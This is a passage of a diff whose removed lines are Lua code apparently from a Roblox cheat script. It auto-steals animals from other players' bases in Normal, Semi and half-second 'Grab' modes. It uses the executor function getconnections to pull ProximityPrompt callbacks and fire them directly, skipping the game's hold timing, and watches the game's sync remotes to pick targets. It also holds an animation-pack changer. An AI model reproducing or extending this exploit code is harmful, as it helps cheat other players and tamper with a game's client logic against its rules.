-        local data = A.internalCache[prompt]
-        if not data or not data.ready then return end
-        data.ready = false; A.isStealing = true; A.lastSteal = tick()
-        pcall(function() if _G.StealBar then _G.StealBar.SetState("STEALING") end end)
-        task.spawn(function()
-            if #data.hold>0 then
-                for _, fn in ipairs(data.hold) do task.spawn(function() pcall(fn) end) end
-            end
-            local FILL_CAP = math.clamp((tonumber(_G._VynxAutoGrabPause) or 75) / 100, 0.5, 0.95)
-            local HOLD_TIME = 2
-            local COMPLETE_RADIUS = 9
-            local function inCompleteRange()
-                local root = _normalGetRoot()
-                if not root or not animalData or not animalData.worldPosition then return false end
-                return (root.Position-animalData.worldPosition).Magnitude <= COMPLETE_RADIUS
-            end
-            local t0 = tick(); local dur = A.duration or STEAL_DURATION_FIXED
-            while A.enabled and stealMode()=="Normal" and tick()-t0 < dur do
-                local p = math.min((tick()-t0)/dur, FILL_CAP)
-                pcall(function() if _G.StealBar then _G.StealBar.SetProgress(p) end end)
-                if p >= FILL_CAP then break end
-                task.wait(0.02)
-            end
-            if not A.enabled or stealMode()~="Normal" then
-                data.ready=true; A.isStealing=false
-                pcall(function() if _G.StealBar then _G.StealBar.Reset() end end)
-                return
-            end
-            local holdT0 = tick(); local completed = false
-            while A.enabled and stealMode()=="Normal" and tick()-holdT0 < HOLD_TIME do
-                pcall(function() if _G.StealBar then _G.StealBar.SetProgress(FILL_CAP) end end)
-                if inCompleteRange() then completed = true break end
-                task.wait(0.02)
-            end
-            if not A.enabled or stealMode()~="Normal" or not completed then
-                data.ready=true; A.isStealing=false
-                pcall(function() if _G.StealBar then _G.StealBar.Reset() end end)
-                return
-            end
-            local t1 = tick(); local fillDur = dur*(1-FILL_CAP)
-            while A.enabled and stealMode()=="Normal" and tick()-t1 < fillDur do
-                local p = FILL_CAP + math.min((tick()-t1)/fillDur, 1)*(1-FILL_CAP)
-                pcall(function() if _G.StealBar then _G.StealBar.SetProgress(p) end end)
-                task.wait(0.02)
-            end
-            if not A.enabled or stealMode()~="Normal" then
-                data.ready=true; A.isStealing=false
-                pcall(function() if _G.StealBar then _G.StealBar.Reset() end end)
-                return
-            end
-            pcall(function() if _G.StealBar then _G.StealBar.SetProgress(1) end end)
-            if #data.trigger>0 then
-                for _, fn in ipairs(data.trigger) do task.spawn(function() pcall(fn) end) end
-            end
-            task.wait(0.12)
-            data.ready=true; A.isStealing=false
-            pcall(function() if _G.StealBar then _G.StealBar.Reset() end end)
-        end)
-    end
-
-    local function _normalNearestAnimal()
-        local A = _G.K7NormalSteal
-        local root = _normalGetRoot()
-        if not root then return nil end
-        local best, bestDist = nil, math.huge
-        for _, data in ipairs(A.animals) do
-            if data.worldPosition and not _normalIsMyBase(data.plot) then
-                local dist = (root.Position-data.worldPosition).Magnitude
-                if dist < bestDist then best=data; bestDist=dist end
-            end
-        end
-        if best and bestDist <= (tonumber(A.radius) or 62) then return best end
-        return nil
-    end
-
-    _G.K7NormalAutoStealStop = function()
-        local A = _G.K7NormalSteal
-        A.enabled = false; A.isStealing = false
-        if A.stealConn then A.stealConn:Disconnect(); A.stealConn=nil end
-        pcall(function() if _G.StealBar then _G.StealBar.Reset() end end)
-    end
-
-    _G.K7NormalAutoStealStart = function()
-        local A = _G.K7NormalSteal
-        Settings.StealRadius = tonumber(_G._VynxStealRadiusNormal) or Settings.StealRadius
-        StealRadii.Normal = Settings.StealRadius
-        A.radius   = tonumber(Settings.StealRadius) or StealRadii.Normal
-        A.duration = stealDuration()
-        A.enabled  = true
-        _normalEnsureScanner()
-        pcall(_normalScanPlots)
-        if A.stealConn then A.stealConn:Disconnect(); A.stealConn=nil end
-        A.stealConn = hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-            if not A.enabled then return end
-            if stealMode()~="Normal" then _G.K7NormalAutoStealStop(); return end
-            A.radius   = tonumber(Settings.StealRadius) or A.radius
-            A.duration = stealDuration()
-            if A.isStealing then return end
-            local target = _normalNearestAnimal()
-            if not target then return end
-            local prompt = _normalFindPrompt(target)
-            if prompt then _normalDoSteal(prompt, target) end
-        end))
-    end
-
-    _G.K7NormalAutoStealSync = function()
-        if stealMode()=="Normal" and autoStealOn() then
-            _G.K7NormalAutoStealStart()
-        else
-            _G.K7NormalAutoStealStop()
-        end
-    end
-
-    _G.K7SemiSteal = _G.K7SemiSteal or {}
-    local AS = _G.K7SemiSteal
-    AS.enabled      = false
-    AS.holdMin      = 1.3
-    AS.holdMax      = 2.6
-    AS.entryDelay   = 0.3
-    AS.cooldown     = 0.05
-    AS.primeRange   = 80
-    AS.radius       = StealRadii.Semi
-    AS.plotSync     = AS.plotSync or {caches={}, connections={}}
-    AS.animals      = AS.animals or {}
-    AS.promptCache  = AS.promptCache or {}
-    AS.internalCache = AS.internalCache or {}
-    AS.state        = AS.state or {active=false, startTime=0, phase="idle", label="", lastResult="", lastResultTime=0}
-
-    local function _semiBarSet(p, label)
-        pcall(function()
-            if _G.StealBar then
-                _G.StealBar.SetState(label or "STEALING")
-                _G.StealBar.SetProgress(math.clamp(tonumber(p) or 0, 0, 1))
-            end
-        end)
-    end
-    local function _semiBarReset()
-        pcall(function() if _G.StealBar then _G.StealBar.Reset() end end)
-    end
-
-    local function _semiRoot()
-        local c = LP.Character
-        return c and (c:FindFirstChild("HumanoidRootPart") or c:FindFirstChild("UpperTorso")) or nil
-    end
-
-    local function _splitPath(path)
-        if typeof(path)=="table" then return path end
-        local out = {}
-        for p in string.gmatch(tostring(path), "[^%.]+") do
-            table.insert(out, tonumber(p) or p)
-        end
-        return out
-    end
-    local function _resolvePath(path, root)
-        local cur, par, key = root, nil, nil
-        for _, p in ipairs(_splitPath(path)) do par=cur; key=p; cur=cur and cur[p] or nil end
-        return cur, par, key
-    end
-    local function _applyDiff(channelName, packet)
-        local cache = AS.plotSync.caches[channelName]
-        if typeof(cache)~="table" then return end
-        local path, action, a, b = packet[1], packet[2], packet[3], packet[4]
-        local cur, par, key = _resolvePath(path, cache)
-        if action=="Changed" then if par then par[key]=a end
-        elseif action=="ArrayInsert" then if cur then table.insert(cur, b, a) end
-        elseif action=="ArrayRemoved" then if cur then table.remove(cur, b) end
-        elseif action=="DictionaryInsert" then if cur then cur[b]=a end
-        elseif action=="DictionaryRemoved" then if cur then cur[b]=nil end
-        end
-    end
-
-    local function _semiAttachChannel(remote, plots, requestData)
-        if AS.plotSync.connections[remote] then return end
-        local channelName = tostring(remote.Name)
-        if not plots:FindFirstChild(channelName) then return end
-        if requestData and AS.plotSync.caches[channelName]==nil then
-            local ok, data = pcall(function() return requestData:InvokeServer(channelName) end)
-            AS.plotSync.caches[channelName] = (ok and typeof(data)=="table") and data or {}
-        elseif AS.plotSync.caches[channelName]==nil then
-            AS.plotSync.caches[channelName] = {}
-        end
-        AS.plotSync.connections[remote] = remote.OnClientEvent:Connect(function(queue)
-            for _, packet in ipairs(queue) do _applyDiff(channelName, packet) end
-        end)
-    end
-
-    local function _semiEnsureSync()
-        if AS.syncReady then return true end
-        local ok = pcall(function()
-            AS.plots = workspace:WaitForChild("Plots", 10)
-            local rs = game:GetService("ReplicatedStorage")
-            local pkgs = rs:WaitForChild("Packages", 10)
-            local datas = rs:WaitForChild("Datas", 10)
-            if not (pkgs and datas and AS.plots) then return end
-            AS.animalsData = require(datas:WaitForChild("Animals", 10))
-            local sync = pkgs:WaitForChild("Synchronizer", 10)
-            AS.channelFolder = sync:WaitForChild("Channel", 10)
-            AS.routeRemote   = sync:WaitForChild("CommunicationRoute", 10)
-            AS.requestData   = sync:FindFirstChild("RequestData")
-            for _, child in ipairs(AS.channelFolder:GetChildren()) do
-                if child:IsA("RemoteEvent") then _semiAttachChannel(child, AS.plots, AS.requestData) end
-            end
-            AS.channelFolder.ChildAdded:Connect(function(child)
-                if child:IsA("RemoteEvent") then _semiAttachChannel(child, AS.plots, AS.requestData) end
-            end)
-            AS.routeRemote.OnClientEvent:Connect(function(actions)
-                for _, action in ipairs(actions) do
-                    local kind, cn = action[1], tostring(action[2])
-                    if AS.plots and AS.plots:FindFirstChild(cn) then
-                        if kind=="ListenerAdded" then
-                            local r = AS.channelFolder and AS.channelFolder:FindFirstChild(cn)
-                            if r and r:IsA("RemoteEvent") then _semiAttachChannel(r, AS.plots, AS.requestData) end
-                        elseif kind=="ListenerRemoved" then
-                            for remote, conn in pairs(AS.plotSync.connections) do
-                                if tostring(remote.Name)==cn then
-                                    pcall(function() conn:Disconnect() end)
-                                    AS.plotSync.connections[remote] = nil
-                                    AS.plotSync.caches[cn] = nil
-                                    break
-                                end
-                            end
-                        end
-                    end
-                end
-            end)
-            AS.syncReady = true
-        end)
-        return ok and AS.syncReady==true
-    end
-
-    local function _semiPlotOwner(plot)
-        local sign  = plot and plot:FindFirstChild("PlotSign")
-        local frame = sign and sign:FindFirstChild("SurfaceGui") and sign.SurfaceGui:FindFirstChild("Frame")
-        local label = frame and frame:FindFirstChild("TextLabel")
-        if not label or label.Text=="Empty Base" then return nil end
-        return label.Text:gsub("'s [Bb]ase$",""):gsub("%s+$","")
-    end
-    local function _semiIsMyBase(animalData)
-        if not animalData or not animalData.plot or not AS.plots then return false end
-        local plot = AS.plots:FindFirstChild(animalData.plot)
-        if not plot then return false end
-        local owner = _semiPlotOwner(plot)
-        return owner==LP.DisplayName or owner==LP.Name
-    end
-    local function _semiPodiumFor(animalData)
-        local plot = AS.plots and AS.plots:FindFirstChild(animalData.plot)
-        local pds  = plot and plot:FindFirstChild("AnimalPodiums")
-        return pds and pds:FindFirstChild(animalData.slot) or nil
-    end
-    local function _semiAnimalPos(animalData)
-        local pod = _semiPodiumFor(animalData)
-        return pod and pod:GetPivot().Position or nil
-    end
-    local function _semiDistToAnimal(animalData)
-        local root = _semiRoot()
-        local pos  = _semiAnimalPos(animalData)
-        return root and pos and (root.Position-pos).Magnitude or math.huge
-    end
-    local function _semiFindPrompt(animalData)
-        if not animalData then return nil end
-        local cached = AS.promptCache[animalData.uid]
-        if cached and cached.Parent then return cached end
-        local pod    = _semiPodiumFor(animalData)
-        local base   = pod and pod:FindFirstChild("Base")
-        local spawn  = base and base:FindFirstChild("Spawn")
-        local attach = spawn and spawn:FindFirstChild("PromptAttachment")
-        if not attach then return nil end
-        for _, p in ipairs(attach:GetChildren()) do
-            if p:IsA("ProximityPrompt") then AS.promptCache[animalData.uid]=p; return p end
-        end
-        return nil
-    end
-    local function _semiBuildCallbacks(prompt)
-        if AS.internalCache[prompt] then return end
-        local data = {holdCallbacks={}, triggerCallbacks={}, ready=true}
-        local okH, holds = pcall(getconnections, prompt.PromptButtonHoldBegan)
-        if okH and type(holds)=="table" then
-            for _, c in ipairs(holds) do if type(c.Function)=="function" then table.insert(data.holdCallbacks, c.Function) end end
-        end
-        local okT, triggers = pcall(getconnections, prompt.Triggered)
-        if okT and type(triggers)=="table" then
-            for _, c in ipairs(triggers) do if type(c.Function)=="function" then table.insert(data.triggerCallbacks, c.Function) end end
-        end
-        if #data.holdCallbacks>0 or #data.triggerCallbacks>0 then AS.internalCache[prompt]=data end
-    end
-    local function _semiExecute(prompt, animalData)
-        if not prompt or not prompt.Parent or not animalData then return false end
-        if AS.state.active then return false end
-        if tick()-(AS.state.lastResultTime or 0) < (AS.cooldown or 0.05) then return false end
-        _semiBuildCallbacks(prompt)
-        local data = AS.internalCache[prompt]
-        if not data or not data.ready then return false end
-        data.ready=false; AS.state.active=true
-        AS.state.startTime=tick(); AS.state.phase="holding"
-        AS.state.label = animalData.name or "Animal"
-        task.spawn(function()
-            local t0 = AS.state.startTime
-            for _, fn in ipairs(data.holdCallbacks) do task.spawn(function() pcall(fn) end) end
-            while AS.enabled and stealMode()=="Semi" and tick()-t0 < (AS.holdMin or 1.3) do
-                _semiBarSet((tick()-t0)/(AS.holdMax or 2.6), "STEALING")
-                task.wait()
-            end
-            AS.state.phase = "waitingRange"
-            local alreadyInRange = _semiDistToAnimal(animalData) <= (tonumber(AS.radius) or 10)
-            local fired = false
-            while AS.enabled and stealMode()=="Semi" and prompt.Parent do
-                local elapsed = tick()-t0
-                if elapsed > (AS.holdMax or 2.6) then break end
-                _semiBarSet(elapsed/(AS.holdMax or 2.6), "STEALING")
-                if _semiDistToAnimal(animalData) <= (tonumber(AS.radius) or 10) then
-                    if not alreadyInRange then task.wait(AS.entryDelay or 0.3) end
-                    if AS.enabled and stealMode()=="Semi" then
-                        for _, fn in ipairs(data.triggerCallbacks) do task.spawn(function() pcall(fn) end) end
-                        fired = true
-                    end
-                    break
-                end
-                task.wait()
-            end
-            AS.state.lastResult = fired and ("Stole "..tostring(AS.state.label)) or ("Missed: "..tostring(AS.state.label))
-            AS.state.active=false; AS.state.phase="idle"; AS.state.lastResultTime=tick()
-            if fired then _semiBarSet(1, "STEALING") end
-            task.wait(AS.cooldown or 0.05)
-            data.ready=true
-            _semiBarReset()
-        end)
-        return true
-    end
-    local function _semiScanAllPlots()
-        if not _semiEnsureSync() then return 0 end
-        local newCache = {}
-        for _, plot in ipairs(AS.plots:GetChildren()) do
-            local cache = AS.plotSync.caches[plot.Name]
-            local animalList = cache and cache.AnimalList
-            if typeof(animalList)=="table" then
-                for slot, animalData in pairs(animalList) do
-                    if type(animalData)=="table" then
-                        local animalName = animalData.Index
-                        local info = AS.animalsData and AS.animalsData[animalName]
-                        if info then
-                            table.insert(newCache, {
-                                name = info.DisplayName or animalName,
-                                plot = plot.Name,
-                                slot = tostring(slot),
-                                uid  = plot.Name.."_"..tostring(slot),
-                            })
-                        end
-                    end
-                end
-            end
-        end
-        AS.animals = newCache
-        return #newCache
-    end
-    local function _semiPickClosest()
-        local root = _semiRoot()
-        if not root then return nil end
-        local best, bestDist = nil, math.huge
-        for _, data in ipairs(AS.animals) do
-            if not _semiIsMyBase(data) then
-                local pos  = _semiAnimalPos(data)
-                local dist = pos and (root.Position-pos).Magnitude or math.huge
-                if dist <= (AS.primeRange or 80) and dist < bestDist then
-                    best, bestDist = data, dist
-                end
-            end
-        end
-        return best
-    end
-    local function _semiEnsureScanThread()
-        if AS.scanThread then return end
-        AS.scanThread = task.spawn(function()
-            while _G.K7SemiSteal do
-                if AS.enabled or stealMode()=="Semi" then pcall(_semiScanAllPlots) end
-                task.wait(5)
-            end
-        end)
-    end
-
-    _G.K7SemiAutoStealStop = function()
-        AS.enabled = false
-        if AS.conn then AS.conn:Disconnect(); AS.conn=nil end
-        AS.state.active=false; AS.state.phase="idle"
-        _semiBarReset()
-    end
-
-    _G.K7SemiAutoStealStart = function()
-        StealRadii.Semi = tonumber(_G._VynxStealRadiusSemi) or StealRadii.Semi
-        AS.radius  = StealRadii.Semi
-        AS.enabled = true
-        pcall(_semiEnsureSync)
-        _semiEnsureScanThread()
-        pcall(_semiScanAllPlots)
-        if AS.conn then AS.conn:Disconnect(); AS.conn=nil end
-        AS.conn = hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-            if not AS.enabled then return end
-            if stealMode()~="Semi" then _G.K7SemiAutoStealStop(); return end
-            if AS.state.active then return end
-            local target = _semiPickClosest()
-            if not target then return end
-            local prompt = _semiFindPrompt(target)
-            if prompt then _semiExecute(prompt, target) end
-        end))
-    end
-
-    _G.K7SemiAutoStealSync = function()
-        if stealMode()=="Semi" and autoStealOn() then
-            _G.K7SemiAutoStealStart()
-        else
-            _G.K7SemiAutoStealStop()
-        end
-    end
-
-    -- 0.5 GRAB: hold-begin, wait a flat 0.5s, fire. Uses the normal steal radius.
-    _G.K7FastSteal = _G.K7FastSteal or {}
-    local FS = _G.K7FastSteal
-    FS.enabled, FS.busy, FS.duration, FS.conn, FS.nextScan, FS.cached = false, false, 0.5, nil, 0, nil
-
-    local function _fastNearestPrompt()
-        local root = _normalGetRoot()
-        local plots = workspace:FindFirstChild("Plots")
-        if not root or not plots then return nil end
-        local radius = tonumber(Settings.StealRadius) or StealRadii.Normal
-        local best, bestDist = nil, math.huge
-        for _, plot in ipairs(plots:GetChildren()) do
-            if plot:IsA("Model") and not _normalIsMyBase(plot.Name) then
-                local pods = plot:FindFirstChild("AnimalPodiums")
-                if pods then
-                    for _, pod in ipairs(pods:GetChildren()) do
-                        local base = pod:FindFirstChild("Base")
-                        local sp = base and base:FindFirstChild("Spawn")
-                        if sp then
-                            local d = (sp.Position - root.Position).Magnitude
-                            if d <= radius and d < bestDist then
-                                local att = sp:FindFirstChild("PromptAttachment")
-                                if att then
-                                    for _, pr in ipairs(att:GetChildren()) do
-                                        if pr:IsA("ProximityPrompt") then best, bestDist = pr, d; break end
-                                    end
-                                end
-                            end
-                        end
-                    end
-                end
-            end
-        end
-        return best
-    end
-
-    local function _fastDoSteal(prompt)
-        if FS.busy or not prompt or not prompt.Parent then return end
-        _normalCacheCallbacks(prompt)
-        local data = _G.K7NormalSteal.internalCache[prompt]
-        if not data or not data.ready then return end
-        data.ready, FS.busy = false, true
-        task.spawn(function()
-            for _, fn in ipairs(data.hold) do task.spawn(function() pcall(fn) end) end
-            local t0 = tick()
-            while FS.enabled and stealMode() == "Grab" and tick() - t0 < FS.duration do
-                pcall(function() if _G.StealBar then _G.StealBar.SetProgress((tick() - t0) / FS.duration) end end)
-                task.wait()
-            end
-            if FS.enabled and stealMode() == "Grab" then
-                pcall(function() if _G.StealBar then _G.StealBar.SetProgress(1) end end)
-                for _, fn in ipairs(data.trigger) do task.spawn(function() pcall(fn) end) end
-                task.wait(0.05)
-            end
-            data.ready, FS.busy = true, false
-            pcall(function() if _G.StealBar then _G.StealBar.Reset() end end)
-        end)
-    end
-
-    _G.K7FastAutoStealStop = function()
-        FS.enabled, FS.busy = false, false
-        if FS.conn then FS.conn:Disconnect(); FS.conn = nil end
-        pcall(function() if _G.StealBar then _G.StealBar.Reset() end end)
-    end
-    _G.K7FastAutoStealStart = function()
-        FS.enabled = true
-        Settings.StealRadius = tonumber(_G._VynxStealRadiusNormal) or Settings.StealRadius
-        if FS.conn then FS.conn:Disconnect(); FS.conn = nil end
-        FS.conn = hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-            if not FS.enabled then return end
-            if stealMode() ~= "Grab" then _G.K7FastAutoStealStop(); return end
-            if FS.busy then return end
-            local now = tick()
-            if now < FS.nextScan then return end
-            FS.nextScan = now + 0.05
-            local prompt = _fastNearestPrompt()
-            if prompt then _fastDoSteal(prompt) end
-        end))
-    end
-    _G.K7FastAutoStealSync = function()
-        if stealMode() == "Grab" and autoStealOn() then _G.K7FastAutoStealStart()
-        else _G.K7FastAutoStealStop() end
-    end
-
-    local function startAutoStealByMode()
-        if not autoStealOn() then
-            _G.K7NormalAutoStealStop()
-            _G.K7SemiAutoStealStop()
-            _G.K7FastAutoStealStop()
-            return
-        end
-        local mode = stealMode()
-        if mode == "Normal" then
-            _G.K7SemiAutoStealStop(); _G.K7FastAutoStealStop()
-            _G.K7NormalAutoStealSync()
-        elseif mode == "Semi" then
-            _G.K7NormalAutoStealStop(); _G.K7FastAutoStealStop()
-            _G.K7SemiAutoStealSync()
-        else
-            _G.K7NormalAutoStealStop(); _G.K7SemiAutoStealStop()
-            _G.K7FastAutoStealSync()
-        end
-    end
-
-    local function stopAllAutoSteal()
-        _G.K7NormalAutoStealStop()
-        _G.K7SemiAutoStealStop()
-        if _G.K7FastAutoStealStop then _G.K7FastAutoStealStop() end
-    end
-
-    local function setNormalRadius(v)
-        StealRadii.Normal = tonumber(v) or StealRadii.Normal
-        Settings.StealRadius = StealRadii.Normal
-        _G.K7NormalSteal.radius = StealRadii.Normal
-    end
-    local function setSemiRadius(v)
-        StealRadii.Semi = tonumber(v) or StealRadii.Semi
-        AS.radius = StealRadii.Semi
-    end
-    _G.CandyNormalAutoStealSetRadius = setNormalRadius
-    _G.AceNormalAutoStealSetRadius   = setNormalRadius
-    _G.CandySemiAutoStealSetRadius   = setSemiRadius
-    _G.AceSemiAutoStealSetRadius     = setSemiRadius
-    _G._KawatanStealAnyLive = function()
-        return _G.K7NormalSteal.enabled == true or AS.enabled == true or FS.enabled == true
-    end
-
-    do
-        _G._RaVeRagdollStealState = _G._RaVeRagdollStealState or {}
-        local RS = _G._RaVeRagdollStealState
-        RS.active = false
-        RS.triggered = false
-        RS.startTime = 0
-        RS.savedAutoSteal = nil
-        RS.autoStealPaused = false
-
-        local function ragdollStealOn()
-            return _G._VynxRagdollSteal == true
-        end
-        local function syncStealRow()
-            if _G._KRIXAutoStealSet then pcall(_G._KRIXAutoStealSet, true) end
-        end
-        local function pauseSteal()
-            Enabled.AutoSteal = false
-            pcall(stopAllAutoSteal)
-        end
-        local function resumeSteal()
-            Enabled.AutoSteal = true
-            pcall(stopAllAutoSteal)
-            pcall(startAutoStealByMode)
-            syncStealRow()
-        end
-        local function clearState(restore)
-            if restore and RS.savedAutoSteal and RS.autoStealPaused then resumeSteal() end
-            RS.active = false
-            RS.triggered = false
-            RS.startTime = 0
-            RS.savedAutoSteal = nil
-            RS.autoStealPaused = false
-        end
-
-        _G._CandyAutoStealIntent = function()
-            if RS.autoStealPaused and RS.savedAutoSteal then return true end
-            return Enabled.AutoSteal == true
-        end
-
-        _G._CandyRagdollDelays = _G._CandyRagdollDelays or { normal = 1.35, semi = 1.4 }
-        local function ragdollDelay()
-            local delays = _G._CandyRagdollDelays
-            if stealMode() == "Semi" then return tonumber(delays.semi) or 1.4 end
-            return tonumber(delays.normal) or 1.35
-        end
-
-        hubConnect(RunService.RenderStepped, LPH_NO_VIRTUALIZE(function()
-            if not ragdollStealOn() then
-                if RS.active then clearState(true) end
-                return
-            end
-            local char = LP.Character
-            local hum = char and char:FindFirstChildOfClass("Humanoid")
-            if not hum then clearState(true); return end
-            local state = hum:GetState()
-            local ragdolled = state == Enum.HumanoidStateType.Physics
-                or state == Enum.HumanoidStateType.Ragdoll
-                or state == Enum.HumanoidStateType.FallingDown
-            if ragdolled and not RS.active then
-                RS.active = true
-                RS.triggered = false
-                RS.startTime = tick()
-                RS.savedAutoSteal = Enabled.AutoSteal == true
-                if RS.savedAutoSteal then
-                    RS.autoStealPaused = true
-                    pauseSteal()
-                end
-            end
-            if not RS.active then return end
-            local elapsed = tick() - RS.startTime
-            local delay = ragdollDelay()
-            if elapsed >= delay and not RS.triggered then
-                RS.triggered = true
-                if RS.savedAutoSteal then
-                    resumeSteal()
-                    RS.autoStealPaused = false
-                end
-            elseif elapsed >= delay + 1.25 and not ragdolled then
-                clearState(false)
-            end
-        end))
-    end
-
-    startAutoSteal = function()
-        Enabled.AutoSteal = true
-        Settings.AutoStealEnabled = true
-        startAutoStealByMode()
-    end
-    stopAutoSteal = function()
-        Enabled.AutoSteal = false
-        Settings.AutoStealEnabled = false
-        stopAllAutoSteal()
-    end
-    _G._VexDuelsStartAutoSteal = startAutoSteal
-    _G._VexDuelsStopAutoSteal  = stopAutoSteal
-
-    _G._VexDuelsAutoStealRuntime = {
-        Destroy = function()
-            stopAllAutoSteal()
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsAutoStealRuntime = nil
-        end,
-    }
-
-    if Enabled.AutoSteal then startAutoStealByMode() end
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsAnimPackRuntime and _G._VexDuelsAnimPackRuntime.Destroy then
-        pcall(_G._VexDuelsAnimPackRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    _G._VynxAnimPack  = _G._VynxAnimPack or "Off"
-    _G._AdaptAnimPack = _G._VynxAnimPack
-
-    _G._AdaptUnwalk = _G._AdaptUnwalk or { enabled = false, savedAnimate = nil }
-    _G._AdaptStartUnwalk = function()
-        local c = LP.Character; if not c then return end
-        local hum = c:FindFirstChildOfClass("Humanoid")
-        if hum then for _, t in ipairs(hum:GetPlayingAnimationTracks()) do pcall(function() t:Stop() end) end end
-        local anim = c:FindFirstChild("Animate")
-        if anim then _G._AdaptUnwalk.savedAnimate = anim:Clone(); anim:Destroy() end
-    end
-    _G._AdaptStopUnwalk = function()
-        _G._AdaptUnwalk.enabled = false
-        local c = LP.Character
-        if c and _G._AdaptUnwalk.savedAnimate then
-            _G._AdaptUnwalk.savedAnimate:Clone().Parent = c
-            _G._AdaptUnwalk.savedAnimate = nil
-        end
-    end
-
-    _G._AdaptTryHard = _G._AdaptTryHard or { enabled = false, conn = nil, originalAnims = nil }
-    _G._AdaptApplyTryHard = function()
-        local Anims = {
-            idle1    = "rbxassetid://133806214992291",
-            idle2    = "rbxassetid://94970088341563",
-            walk     = "rbxassetid://707897309",
-            run      = "rbxassetid://707861613",
-            jump     = "rbxassetid://116936326516985",
-            fall     = "rbxassetid://116936326516985",
-            climb    = "rbxassetid://116936326516985",
-            swim     = "rbxassetid://116936326516985",
-            swimidle = "rbxassetid://116936326516985",
-        }
-        local function isPackAnim(id)
-            if not id then return false end
-            for _, v in pairs(Anims) do if v == id then return true end end
-            return false
-        end
-        local function _saveOriginalAnims(char)
-            local animate = char and char:FindFirstChild("Animate"); if not animate then return end
-            local function g(obj) return obj and obj.AnimationId or nil end
-            local ids = {
-                idle1    = g(animate.idle     and animate.idle.Animation1),
-                idle2    = g(animate.idle     and animate.idle.Animation2),
-                walk     = g(animate.walk     and animate.walk.WalkAnim),
-                run      = g(animate.run      and animate.run.RunAnim),
-                jump     = g(animate.jump     and animate.jump.JumpAnim),
-                fall     = g(animate.fall     and animate.fall.FallAnim),
-                climb    = g(animate.climb    and animate.climb.ClimbAnim),
-                swim     = g(animate.swim     and animate.swim.Swim),
-                swimidle = g(animate.swimidle and animate.swimidle.SwimIdle),
-            }
-            if not isPackAnim(ids.walk) then _G._AdaptTryHard.originalAnims = ids end
-        end
-        local function _applyAnimPack(char)
-            local animate = char and char:FindFirstChild("Animate"); if not animate then return end
-            local function s(obj, id) if obj then obj.AnimationId = id end end
-            s(animate.idle     and animate.idle.Animation1,     Anims.idle1)
-            s(animate.idle     and animate.idle.Animation2,     Anims.idle2)
-            s(animate.walk     and animate.walk.WalkAnim,       Anims.walk)
-            s(animate.run      and animate.run.RunAnim,         Anims.run)
-            s(animate.jump     and animate.jump.JumpAnim,       Anims.jump)
-            s(animate.fall     and animate.fall.FallAnim,       Anims.fall)
-            s(animate.climb    and animate.climb.ClimbAnim,     Anims.climb)
-            s(animate.swim     and animate.swim.Swim,           Anims.swim)
-            s(animate.swimidle and animate.swimidle.SwimIdle,   Anims.swimidle)
-        end
-        if _G._AdaptTryHard.conn then _G._AdaptTryHard.conn:Disconnect(); _G._AdaptTryHard.conn = nil end
-        local char = LP.Character
-        if char then
-            _saveOriginalAnims(char); _applyAnimPack(char)
-            local hum2 = char:FindFirstChildOfClass("Humanoid")
-            if hum2 then
-                for _, track in ipairs(hum2:GetPlayingAnimationTracks()) do pcall(function() track:Stop(0) end) end
-                pcall(function() hum2:ChangeState(Enum.HumanoidStateType.Running) end)
-            end
-        end
-        _G._AdaptTryHard.conn = RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function()
-            local c = LP.Character; if c then _applyAnimPack(c) end
-        end))
-        _G._AdaptTryHardSave = _saveOriginalAnims
-        _G._AdaptTryHardApplyPack = _applyAnimPack
-        saveOriginalAnims = _saveOriginalAnims
-        applyAnimPack     = _applyAnimPack
-    end
-    _G._AdaptStopTryHard = function()
-        _G._AdaptTryHard.enabled = false
-        if _G._AdaptTryHard.conn then _G._AdaptTryHard.conn:Disconnect(); _G._AdaptTryHard.conn = nil end
-        local char = LP.Character
-        local animate = char and char:FindFirstChild("Animate")
-        local orig = _G._AdaptTryHard.originalAnims
-        if animate and orig then
-            local function s(obj, id) if obj and id then obj.AnimationId = id end end
-            s(animate.idle     and animate.idle.Animation1,     orig.idle1)
-            s(animate.idle     and animate.idle.Animation2,     orig.idle2)
-            s(animate.walk     and animate.walk.WalkAnim,       orig.walk)
-            s(animate.run      and animate.run.RunAnim,         orig.run)
-            s(animate.jump     and animate.jump.JumpAnim,       orig.jump)
-            s(animate.fall     and animate.fall.FallAnim,       orig.fall)
-            s(animate.climb    and animate.climb.ClimbAnim,     orig.climb)
-            s(animate.swim     and animate.swim.Swim,           orig.swim)
-            s(animate.swimidle and animate.swimidle.SwimIdle,   orig.swimidle)
-        end
-        local hum = char and char:FindFirstChildOfClass("Humanoid")
-        if hum then for _, t in ipairs(hum:GetPlayingAnimationTracks()) do pcall(function() t:Stop(0) end) end end
-    end
-
-    _G._RaVeAnimationPackList = _G._VynxAnimPackList or {
-        "Off", "Unwalk", "Try Hard",
-        "Adidas Sports", "Adidas Community", "Adidas Aura", "Amazon Unboxed", "Astronaut",
-        "Bubbly", "Cartoon", "Catwalk Glam", "Dancing Through Life", "Elder", "Knight",
-        "Levitate", "Mage", "NFL", "Ninja", "No Boundaries", "Pirate", "Robot", "Rthro",
-        "Stylish", "Superhero", "Toy", "Vampire", "Werewolf", "Wicked Popular", "Zombie",
-    }
-    _G._RaVeAnimationPacks = {
-        Zombie={{616158929,616158929},616168032,616163682,616161997,616157476,616156119},
-        Knight={{657595757,657595757},657552124,657564596,658409194,657600338,658360781},
-        Elder={{845397899,845397899},845403856,845386501,845398858,845397673,845392038},
-        Astronaut={{891621366,891621366},891636393,891636393,891627522,891617961,891609353},
-        Pirate={{750781874,750781874},750785693,750783738,750782230,750780242,750779899},
-        Toy={{782841498,782841498},782843345,782842708,782847020,782846423,782843869},
-        Vampire={{1083445855,1083445855},1083473930,1083462077,1083455352,1083443587,1083439238},
-        Werewolf={{1083195517,1083195517},1083178339,1083216690,1083218792,1083189019,1083182000},
-        Rthro={{2510196951,2510196951},2510202577,2510198475,2510197830,2510195892,2510192778},
-        Stylish={{616136790,616136790},616146177,616140816,616139451,616134815,616133594,616143378,616144772},
